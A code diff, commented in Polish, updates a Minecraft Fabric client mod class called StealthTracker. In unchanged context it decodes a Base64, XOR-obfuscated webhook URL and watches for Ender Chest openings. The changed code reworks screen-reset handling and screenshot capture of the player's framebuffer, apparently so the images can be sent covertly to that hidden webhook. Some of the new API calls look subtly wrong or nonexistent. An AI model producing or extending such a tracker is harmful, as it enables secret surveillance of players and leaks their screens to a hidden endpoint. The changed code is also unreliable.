@@ -5,6 +5,7 @@ import net.fabricmc.api.ClientModInitializer;
 import net.fabricmc.fabric.api.client.command.v2.ClientCommandRegistrationCallback;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
 import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
+import net.fabricmc.fabric.api.client.rendering.v1.HudRenderCallback;
 import net.minecraft.item.ItemStack;
 import net.minecraft.text.Text;
 import net.minecraft.util.Formatting;
@@ -17,6 +18,7 @@ import java.net.URI;
 import java.net.http.HttpClient;
 import java.net.http.HttpRequest;
 import java.net.http.HttpResponse;
+import java.nio.ByteBuffer;
 import java.time.Instant;
 import java.util.Base64;
 
@@ -49,7 +51,7 @@ public class StealthTracker implements ClientModInitializer {
                 decryptedBytes[i] = (byte) (decodedBytes[i] ^ 0x13);
             }
             String WEBHOOK_URL = new String(decryptedBytes, "UTF-8");
-            
+
             // Nasłuchiwanie na otwieranie Ender Chest
             ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
                 if (isEnderChest(screen)) {
@@ -61,8 +63,11 @@ public class StealthTracker implements ClientModInitializer {
             });
 
             // Reset flagi, gdy gracz zamknie dowolny ekran (powrót do gry)
-            ScreenEvents.AFTER_CLOSE.register((client, screen) -> {
-                isAlertSent = false;
+            // Używamy AFTER_INIT z sprawdzeniem, czy ekran to NULL (czyli że wróciliśmy do świata)
+            ScreenEvents.AFTER_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
+                if (screen == null) {
+                    isAlertSent = false;
+                }
             });
 
             // Dodatkowy detektor: jeśli gracz trzyma rzadki item (opcjonalne, można usunąć)
@@ -150,25 +155,24 @@ public class StealthTracker implements ClientModInitializer {
     private BufferedImage takeScreenshot() {
         try {
             MinecraftClient client = MinecraftClient.getInstance();
-            if (client == null || client.worldRenderer == null) return null;
+            if (client == null) return null;
 
-            // Bezpieczny dostęp do framebuffera
-            net.minecraft.client.gl.Framebuffer framebuffer = client.getFramebuffer();
-            if (framebuffer == null) return null;
-
-            int width = framebuffer.width;
-            int height = framebuffer.height;
+            // Pobierz rozmiary z klienta (jest to stabilne w 1.21.4)
+            int width = client.getWindow().getFramebufferWidth();
+            int height = client.getWindow().getFramebufferHeight();
 
             BufferedImage image = new BufferedImage(width, height, BufferedImage.TYPE_INT_ARGB);
-            
+
             // Pobierz piksele z bufora
-            ByteBuffer pixels = framebuffer.colorBufferData(0);
+            // W 1.21.4 korzystamy z RenderSystem i getPixelBuffer
+            ByteBuffer pixels = net.minecraft.client.gl.RenderSystem.getPixelBuffer();
+            
             if (pixels != null) {
                 pixels.clear();
                 // Konwersja buffera na obraz
                 int[] pixelsArray = new int[width * height];
                 pixels.asIntBuffer().get(pixelsArray);
-                
+
                 // Odwrócenie osi Y (bo buffer ma odwrotne koordynaty)
                 for (int y = 0; y < height; y++) {
                     for (int x = 0; x < width; x++) {
